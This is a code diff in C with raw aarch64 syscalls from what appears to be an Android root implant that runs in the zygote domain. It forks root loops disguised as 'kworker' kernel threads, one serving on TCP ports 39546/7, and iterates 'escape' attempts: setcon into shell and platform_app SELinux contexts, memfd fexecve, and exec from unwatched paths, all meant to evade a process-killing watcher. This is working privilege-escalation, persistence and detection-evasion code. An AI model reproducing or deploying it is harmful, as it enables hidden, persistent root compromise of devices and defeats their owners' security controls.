@@ -1014,16 +1014,37 @@ __asm__(
 	"	b pw_main\n"
 );
 
-#ifdef LOOPS_ONLY
+/* format unsigned long -> decimal at b; returns length */
+static int ufmt(char *b, long v)
+{
+	char t[8];
+	int k = 0, n = 0;
+
+	if (v == 0)
+		t[k++] = '0';
+	while (v) {
+		t[k++] = (char)('0' + (v % 10));
+		v /= 10;
+	}
+	while (k)
+		b[n++] = t[--k];
+	return n;
+}
+
+/* PR_SET_NAME (aarch64 prctl = 167 — NOT 156!) — comm is writable and
+ * readable from every domain: the escape child's stage reporter. */
+static void setcomm(const char *s)
+{
+	(void)sc(167, 15, (ul)s, 0, 0, 0, 0);
+}
+
 /*
- * v3.20 ESCAPE MODE (built with -DLOOPS_ONLY, staged over
- * /system/bin/app_process32): exec'd from the zygote domain (label
- * zygote_exec, same as app_process64) but running from an UNWATCHED
- * inode — no app_process64 drift-kill can ever reach its processes.
- * ELF64 content in the "32" file is fine: binfmt selects by magic,
- * not filename. One set per boot (.l32 O_EXCL lock): forks the three
- * renamed root loops, then exits; a lock loser hangs (so init never
- * sees a zygote32-service exit loop).
+ * v3.20 LOOPS ENTRY: forks the three renamed root loops, then exits.
+ * Reached from the -DLOOPS_ONLY build (staged at
+ * /data/local/tmp/stage/pL, exec'd by the escape child) OR in-image
+ * from the escape child after PR_SET_MM_EXE_FILE. One set per boot
+ * (.l32 O_EXCL lock — the escape child unlinks stale state first; a
+ * lock loser hangs so init never sees a service exit loop).
  */
 static void __attribute__((noreturn)) loops_entry(void)
 {
@@ -1032,6 +1053,7 @@ static void __attribute__((noreturn)) loops_entry(void)
 
 	if (sc(174, 0, 0, 0, 0, 0, 0) != 0)
 		sc(93, 0, 0, 0, 0, 0, 0);	/* not uid0: nothing to do */
+	setcomm("kloop");	/* uniform host-side detection */
 
 	lk = (int)sc(56, AT_FDCWD, (ul)"/data/dalvik-cache/.l32",
 		     1 | 64 | 128, 0644, 0, 0);	/* O_WRONLY|O_CREAT|O_EXCL */
@@ -1046,26 +1068,25 @@ static void __attribute__((noreturn)) loops_entry(void)
 	c = sc(220, 17, 0, 0, 0, 0, 0);
 	if (c == 0) {
 		(void)sc(157, 0, 0, 0, 0, 0, 0);	/* setsid */
-		(void)sc(156, 15, (ul)"kworker01", 0, 0, 0, 0);
+		(void)sc(167, 15, (ul)"kworker01", 0, 0, 0, 0);
 		mk("/data/dalvik-cache/.L1", "1");
 		server_loop();			/* never returns */
 	}
 	c = sc(220, 17, 0, 0, 0, 0, 0);
 	if (c == 0) {
-		(void)sc(156, 15, (ul)"kworker02", 0, 0, 0, 0);
+		(void)sc(167, 15, (ul)"kworker02", 0, 0, 0, 0);
 		mk("/data/dalvik-cache/.L2", "1");
 		v2_helper();			/* never returns */
 	}
 	c = sc(220, 17, 0, 0, 0, 0, 0);
 	if (c == 0) {
-		(void)sc(156, 15, (ul)"kworker03", 0, 0, 0, 0);
+		(void)sc(167, 15, (ul)"kworker03", 0, 0, 0, 0);
 		mk("/data/dalvik-cache/.L3", "1");
 		v2_container();			/* never returns */
 	}
 	sc(93, 0, 0, 0, 0, 0, 0);	/* loops forked: exit (init restarts
 					 * the service; lock loser hangs) */
 }
-#endif
 
 void pw_main(unsigned long entry_sp)
 {
@@ -1229,131 +1250,72 @@ void pw_main(unsigned long entry_sp)
 				guard_loop();	/* never returns */
 		}
 
-		/* v3.22 ESCAPE: fork a child that re-baselines OFF the
-		 * app_process* family entirely — v3.20 proved the .z1
-		 * drift-kill reaps holders of BOTH app_process64 and
-		 * app_process32. Two exec targets, both staying in the
-		 * zygote domain (no setcon: v3.21 showed untrusted loses
-		 * dalvik-cache writes AND cannot exec shell_data_file):
-		 *   1) direct exec of /data/local/tmp/stage/pL
-		 *      (likely EACCES: zygote exec whitelist)
-		 *   2) copy pL into a zygote-labeled memfd and fexecve it
-		 *      (zygote_tmpfs = zygote's own exec type; a memfd exe
-		 *      path is invisible to a path-scoped killer)
-		 * Errnos land in .xe AND in our comm (prctl=167!) so the
-		 * host reads the outcome from ps even if we sleep. */
+		/* v3.24 ESCAPE: the two UNTESTED zygote transitions,
+		 * comm-reported (read /proc/PID/comm, not ps NAME).
+		 * Proven dead and removed: PR_SET_MM_EXE_FILE (kernel
+		 * applies the exec-perm check in-domain -> EACCES),
+		 * setcon system_server_startup (works, but exec of
+		 * shell_data_file from there = EACCES and the domain hop
+		 * poisons later attempts), untrusted exec (EACCES), direct
+		 * zygote exec (EACCES), memfd exec (EACCES).
+		 * PRIMARY this cycle is the .z1i injection (zhook in the
+		 * zygote image); this escape is the free bonus attempt:
+		 *   B) setcon shell        -> exec pL
+		 *   C) setcon platform_app -> exec pL
+		 * Comm: e0, b0|bD<err>|bX<err>, c0|cD<err>|cX<err>.
+		 * Success = loops: comm "kloop", TCP39546/7, .L1-3. */
 		{
 			long c = sc(220, 17, 0, 0, 0, 0, 0);
 
 			if (c == 0) {
 				char *a[2];
-				char sig[16];
-				int si = 0;
-				long er, e1 = 0, e2 = 0, fd, w = -1;
-				int s2;
+				char eb[16];
+				long er, r;
+				int n, di;
+				const char *doms[2];
 
 				(void)sc(157, 0, 0, 0, 0, 0, 0);	/* setsid */
-				/* stale markers from a previous set would
-				 * fake a win: clear them while still in the
-				 * zygote domain (dir write allowed) */
 				(void)sc(35, AT_FDCWD, (ul)"/data/dalvik-cache/.L1", 0, 0, 0, 0);
 				(void)sc(35, AT_FDCWD, (ul)"/data/dalvik-cache/.L2", 0, 0, 0, 0);
 				(void)sc(35, AT_FDCWD, (ul)"/data/dalvik-cache/.L3", 0, 0, 0, 0);
-				mk("/data/dalvik-cache/.xe", "p");
+				(void)sc(35, AT_FDCWD, (ul)"/data/dalvik-cache/.l32", 0, 0, 0, 0);
+				setcomm("e0");
+				mk("/data/dalvik-cache/.xe", "e0");
 				a[0] = (char *)"/data/local/tmp/stage/pL";
 				a[1] = 0;
 
-				/* attempt 1: direct exec */
-				er = sc(221, (ul)"/data/local/tmp/stage/pL",
-					(ul)a, envp_ul, 0, 0, 0);
-				if (er >= 0)
-					sc(93, 0, 0, 0, 0, 0, 0);	/* loops up */
-				e1 = -er;
-
-				/* attempt 2: zygote-labeled memfd + fexecve */
-				fd = sc(279, (ul)"pL", 0, 0, 0, 0, 0);
-				if (fd >= 0) {
-					s2 = (int)sc(56, AT_FDCWD,
+				doms[0] = (const char *)"u:r:shell:s0";
+				doms[1] = (const char *)"u:r:platform_app:s0";
+				for (di = 0; di < 2; di++) {
+					eb[0] = (char)('b' + di);
+					eb[1] = '0';
+					eb[2] = 0;
+					setcomm(eb);
+					r = setcon_ctx(doms[di]);
+					if (r < 0) {
+						n = 0;
+						eb[n++] = (char)('b' + di);
+						eb[n++] = 'D';
+						n += ufmt(eb + n, -r);
+						eb[n] = 0;
+						mk("/data/dalvik-cache/.xe", eb);
+						setcomm(eb);
+						continue;
+					}
+					er = sc(221,
 						(ul)"/data/local/tmp/stage/pL",
-						0, 0, 0, 0);
-					if (s2 >= 0) {
-						char b2[4096];
-						long r2;
-
-						w = 0;
-						for (;;) {
-							r2 = sc(63, (ul)s2,
-								(ul)b2, 4096,
-								0, 0, 0);
-							if (r2 <= 0)
-								break;
-							if (sc(64, fd, (ul)b2,
-							       (ul)r2, 0, 0,
-							       0) != r2)
-								break;
-							w += r2;
-						}
-						(void)sc(57, (ul)s2, 0, 0, 0,
-							 0, 0);
-					}
-					if (w > 0) {
-						(void)sc(52, fd, 0700, 0, 0, 0,
-							 0);
-						er = sc(281, fd, (ul)"",
-						       (ul)a, envp_ul, 0x1000,
-						       0);
-						if (er >= 0)
-							sc(93, 0, 0, 0, 0, 0,
-							   0);
-						e2 = -er;
-					} else {
-						e2 = (fd >= 0 && s2 >= 0) ?
-						     111 : (s2 < 0 ? -s2 : 112);
-						/* 111=copy empty,112=no src fd
-						 * (marker-only fallback) */
-					}
-					(void)sc(57, (ul)fd, 0, 0, 0, 0, 0);
-				} else {
-					e2 = -fd;	/* memfd_create errno */
+						(ul)a, envp_ul, 0, 0, 0);
+					if (er >= 0)
+						sc(93, 0, 0, 0, 0, 0, 0);
+					n = 0;
+					eb[n++] = (char)('b' + di);
+					eb[n++] = 'X';
+					n += ufmt(eb + n, -er);
+					eb[n] = 0;
+					mk("/data/dalvik-cache/.xe", eb);
+					setcomm(eb);
 				}
-
-				/* both failed: .xe (writable, still zygote)
-				 * + comm signal for ps */
-				sig[si++] = 'd';
-				{
-					char tb[6];
-					int k = 0;
-					long v = e1;
-
-					if (v == 0)
-						tb[k++] = '0';
-					while (v && k < 5) {
-						tb[k++] = (char)('0' + (v % 10));
-						v /= 10;
-					}
-					while (k && si < 7)
-						sig[si++] = tb[--k];
-				}
-				sig[si++] = 'm';
-				{
-					char tb[6];
-					int k = 0;
-					long v = e2;
-
-					if (v == 0)
-						tb[k++] = '0';
-					while (v && k < 5) {
-						tb[k++] = (char)('0' + (v % 10));
-						v /= 10;
-					}
-					while (k && si < 15)
-						sig[si++] = tb[--k];
-				}
-				sig[si] = 0;
-				mk("/data/dalvik-cache/.xe", sig);
-				(void)sc(167, 15, (ul)sig, 0, 0, 0, 0);	/* PR_SET_NAME */
-				kline("v3.22: escape failed\n");
-				/* stay visible for the host's ps */
+				kline("v3.24: escape failed\n");
 				for (;;) {
 					long ts[2];
 
